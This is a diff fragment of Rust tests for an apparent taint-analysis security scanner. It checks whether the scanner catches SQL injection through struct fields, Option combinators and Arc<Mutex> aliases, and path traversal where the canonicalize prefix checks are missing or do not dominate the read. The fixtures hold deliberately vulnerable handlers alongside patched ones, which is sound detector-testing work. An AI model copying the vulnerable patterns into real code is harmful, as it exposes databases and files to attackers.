+        async fn vuln_method_tainted_field(Query(q): Query<Params>) {
+            let req = QueryEnvelope {
+                sql: q.filter.clone(),
+                safe_table: "invoices".to_string(),
+            };
+            req.exec_sql();
+        }
+
+        async fn vuln_interproc_tainted_field(Query(q): Query<Params>) {
+            let req = QueryEnvelope {
+                sql: q.filter.clone(),
+                safe_table: "invoices".to_string(),
+            };
+            dispatch_envelope(&req);
+        }
+
+        async fn patched_struct_clean_field(Query(q): Query<Params>) {
+            let req = QueryEnvelope {
+                sql: q.filter.clone(),
+                safe_table: "invoices".to_string(),
+            };
+            let _ = sqlx::raw_sql(&req.safe_table);
+        }
+
+        async fn patched_struct_strong_update(Query(q): Query<Params>) {
+            let mut req = QueryEnvelope {
+                sql: q.filter.clone(),
+                safe_table: "invoices".to_string(),
+            };
+            req.sql = "SELECT 1".to_string();
+            let _ = sqlx::raw_sql(&req.sql);
+        }
+
+        async fn patched_method_clean_field(Query(q): Query<Params>) {
+            let req = QueryEnvelope {
+                sql: q.filter.clone(),
+                safe_table: "invoices".to_string(),
+            };
+            req.exec_safe_table();
+        }
+
+        async fn patched_interproc_clean_field(Query(q): Query<Params>) {
+            let req = QueryEnvelope {
+                sql: "SELECT 1".to_string(),
+                safe_table: q.filter.clone(),
+            };
+            dispatch_envelope(&req);
+        }
+        "#,
+    )]);
+
+    assert_vuln_caught(&rep, "vuln_struct_tainted_field", RuleId::SqlInjection);
+    assert_vuln_caught(&rep, "vuln_method_tainted_field", RuleId::SqlInjection);
+    assert_vuln_caught(&rep, "vuln_interproc_tainted_field", RuleId::SqlInjection);
+
+    for clean_fn in [
+        "patched_struct_clean_field",
+        "patched_struct_strong_update",
+        "patched_method_clean_field",
+        "patched_interproc_clean_field",
+    ] {
+        assert_patched_clean(&rep, clean_fn);
+    }
+}
+
+/// 53. `Option`/`Result` combinator chains (`.map`, `.and_then`, `.ok_or` + `?`) taint vs parsed proofs (CWE-89).
+#[test]
+fn cve_53_option_result_combinator_chain_taint_vs_parsed_proof() {
+    let rep = analyze_files(&[(
+        "src/lib.rs",
+        r#"
+        async fn vuln_combinator_map(Query(q): Query<Params>) {
+            Some(q.term.clone()).map(|s| {
+                let sql = format!("SELECT * FROM accounts WHERE handle = '{s}'");
+                let _ = sqlx::raw_sql(&sql);
+            });
+        }
+
+        async fn vuln_combinator_and_then(Query(q): Query<Params>) {
+            let sql = Some(q.term.clone())
+                .and_then(|s| Some(format!("SELECT * FROM accounts WHERE handle = '{s}'")))
+                .unwrap_or_default();
+            let _ = sqlx::raw_sql(&sql);
+        }
+
+        async fn vuln_combinator_try_operator(Query(q): Query<Params>) -> Result<(), String> {
+            let val = Some(q.term.clone()).ok_or("missing").context("term required")?;
+            let _ = sqlx::raw_sql(&format!("SELECT * FROM accounts WHERE handle = '{val}'"));
+            Ok(())
+        }
+
+        async fn vuln_sanitized_with_tainted_fallback(Query(q): Query<Params>) {
+            let val = q
+                .id
+                .parse::<u64>()
+                .ok()
+                .map(|n| n.to_string())
+                .unwrap_or(q.fallback.clone());
+            let _ = sqlx::raw_sql(&format!("SELECT * FROM accounts WHERE id = '{val}'"));
+        }
+
+        async fn patched_parsed_option_map(Query(q): Query<Params>) {
+            q.id.parse::<u64>().ok().map(|id| {
+                let sql = format!("SELECT * FROM accounts WHERE id = {id}");
+                let _ = sqlx::raw_sql(&sql);
+            });
+        }
+
+        async fn patched_parsed_unwrap_or_const(Query(q): Query<Params>) {
+            let id = q.id.parse::<u64>().unwrap_or(0);
+            let sql = format!("SELECT * FROM accounts WHERE id = {id}");
+            let _ = sqlx::raw_sql(&sql);
+        }
+        "#,
+    )]);
+
+    for vuln_fn in [
+        "vuln_combinator_map",
+        "vuln_combinator_and_then",
+        "vuln_combinator_try_operator",
+        "vuln_sanitized_with_tainted_fallback",
+    ] {
+        assert_vuln_caught(&rep, vuln_fn, RuleId::SqlInjection);
+    }
+
+    for patched_fn in ["patched_parsed_option_map", "patched_parsed_unwrap_or_const"] {
+        assert_patched_clean(&rep, patched_fn);
+        assert_proved_safe(&rep, patched_fn, RuleId::SqlInjection);
+    }
+}
+
+/// 54. `Arc<Mutex<T>>` lock-guard write propagation across aliases vs clean sibling field (CWE-89).
+#[test]
+fn cve_54_arc_mutex_lock_guard_write_propagation_vs_clean_field() {
+    let rep = analyze_files(&[(
+        "src/lib.rs",
+        r#"
+        use std::sync::{Arc, Mutex};
+
+        struct SharedQueryState {
+            sql: String,
+            safe_table: String,
+        }
+
+        async fn vuln_arc_mutex_guard_write(Query(q): Query<Params>) {
+            let shared = Arc::new(Mutex::new(String::new()));
+            let alias = Arc::clone(&shared);
+            {
+                let mut guard = alias.lock().unwrap();
+                *guard = q.filter.clone();
+            }
+            let copied = shared.lock().unwrap().clone();
+            let _ = sqlx::raw_sql(&format!("SELECT * FROM audit WHERE expr = '{copied}'"));
+        }
+
+        async fn vuln_arc_mutex_struct_field_write(Query(q): Query<Params>) {
+            let shared = Arc::new(Mutex::new(SharedQueryState {
+                sql: String::new(),
+                safe_table: "audit".to_string(),
+            }));
+            {
+                let mut guard = shared.lock().unwrap();
+                guard.sql = q.filter.clone();
+            }
+            let snap = shared.lock().unwrap();
+            let _ = sqlx::raw_sql(&snap.sql);
+        }
+
+        async fn patched_arc_mutex_clean_sibling_field(Query(q): Query<Params>) {
+            let shared = Arc::new(Mutex::new(SharedQueryState {
+                sql: String::new(),
+                safe_table: "audit".to_string(),
+            }));
+            {
+                let mut guard = shared.lock().unwrap_or_else(|e| e.into_inner());
+                guard.sql = q.filter.clone();
+            }
+            let snap = shared.lock().unwrap_or_else(|e| e.into_inner());
+            let _ = sqlx::raw_sql(&snap.safe_table);
+        }
+        "#,
+    )]);
+
+    assert_vuln_caught(&rep, "vuln_arc_mutex_guard_write", RuleId::SqlInjection);
+    assert_vuln_caught(&rep, "vuln_arc_mutex_struct_field_write", RuleId::SqlInjection);
+    assert_patched_clean(&rep, "patched_arc_mutex_clean_sibling_field");
+}
+
+/// 55. CFG dominator & post-dominance `PathBuf::join` + `canonicalize` + `starts_with` proof (CWE-22).
+#[test]
+fn cve_55_cfg_post_dominance_canonicalize_starts_with_proof() {
+    let rep = analyze_files(&[(
+        "src/lib.rs",
+        r#"
+        use std::path::PathBuf;
+
+        async fn vuln_canonicalize_missing_prefix_check(
+            Path(rel): Path<String>,
+        ) -> Result<Vec<u8>, ()> {
+            let root = PathBuf::from("/srv/blobs");
+            let joined = root.join(&rel);
+            let resolved = std::fs::canonicalize(&joined).map_err(|_| ())?;
+            std::fs::read(&resolved).map_err(|_| ())
+        }
+
+        async fn vuln_starts_with_log_only_no_early_return(
+            Path(rel): Path<String>,
+        ) -> Result<Vec<u8>, ()> {
+            let root = std::fs::canonicalize("/srv/blobs").map_err(|_| ())?;
+            let joined = root.join(&rel);
+            let resolved = std::fs::canonicalize(&joined).map_err(|_| ())?;
+            if !resolved.starts_with(&root) {
+                tracing::warn!("path escape attempt");
+            }
+            std::fs::read(&resolved).map_err(|_| ())
+        }
+
+        async fn vuln_non_dominating_guard_branch(
+            Path(rel): Path<String>,
+            enforce: bool,
+        ) -> Result<Vec<u8>, ()> {
+            let root = std::fs::canonicalize("/srv/blobs").map_err(|_| ())?;
+            let joined = root.join(&rel);
+            let resolved = std::fs::canonicalize(&joined).map_err(|_| ())?;
+            if enforce {
+                if !resolved.starts_with(&root) {
+                    return Err(());
+                }
+            }
+            std::fs::read(&resolved).map_err(|_| ())
+        }
+
+        async fn patched_dominating_canonicalize_starts_with(
+            Path(rel): Path<String>,
+        ) -> Result<Vec<u8>, ()> {
+            let root = tokio::fs::canonicalize("/srv/blobs").await.map_err(|_| ())?;
+            let joined = root.join(&rel);
+            let resolved = tokio::fs::canonicalize(&joined).await.map_err(|_| ())?;
+            if !resolved.starts_with(&root) {
+                return Err(());
+            }
+            tokio::fs::read(&resolved).await.map_err(|_| ())
+        }
+        "#,
+    )]);
+
+    assert_vuln_caught(&rep, "vuln_canonicalize_missing_prefix_check", RuleId::PathTraversal);
+    assert_vuln_caught(&rep, "vuln_starts_with_log_only_no_early_return", RuleId::PathTraversal);
+    assert_vuln_caught(&rep, "vuln_non_dominating_guard_branch", RuleId::PathTraversal);
+    assert_patched_clean(&rep, "patched_dominating_canonicalize_starts_with");
+    assert_proved_safe(
+        &rep,
+        "patched_dominating_canonicalize_starts_with",
+        RuleId::PathTraversal,
+    );
+
+    // Explicitly verify CFG dominator and post-dominator invariants on the join -> canonicalize -> starts_with -> read shape.
+    let span = SourceSpan {
+        file: PathBuf::from("src/lib.rs"),
+        line: 1,
+        col: 1,
+    };
+    let func = FunctionIr {
+        name: "canonicalize_guard_cfg".into(),
+        qualified_name: "canonicalize_guard_cfg".into(),
+        file: PathBuf::from("src/lib.rs"),
+        span,
+        params: vec![],
+        param_types: vec![],
+        has_self: false,
+        is_handler_like: true,
+        is_test: false,
+        has_auth_extractor: false,
+        uses_cookie_auth: false,
+        has_csrf_guard: false,
+        has_rate_limit: false,
+        verifies_password_or_otp: false,
+        entry: 0,
+        blocks: vec![
+            BasicBlock { id: 0, stmts: vec![], terminates: false }, // join + canonicalize + starts_with check
+            BasicBlock { id: 1, stmts: vec![], terminates: true },  // !starts_with -> return Err(())
+            BasicBlock { id: 2, stmts: vec![], terminates: false }, // verified starts_with branch
+            BasicBlock { id: 3, stmts: vec![], terminates: true },  // fs::read(&resolved)
+        ],
+        edges: vec![
+            (0, 1, EdgeKind::RefineTrue(vec![])),
+            (0, 2, EdgeKind::RefineFalse(vec![])),
+            (2, 3, EdgeKind::Unconditional),
+        ],
+    };
+
+    let cfg = FunctionCfg::build(&func);
+    assert!(cfg.dominates(0, 2));
+    assert!(cfg.dominates(2, 3));
+    assert!(cfg.strictly_dominates(0, 3));
+    assert!(cfg.post_dominates(3, 2));
+    assert!(!cfg.post_dominates(3, 0), "early Err branch prevents sink from post-dominating entry");
+
+    let mut guard_edge = HashSet::new();
+    guard_edge.insert((0, 2));
+    assert!(
+        !cfg.can_reach_without_guards(0, 3, &guard_edge, &HashSet::new()),
+        "blocking the verified starts_with edge must cut every path from entry to read sink"
     );
 }
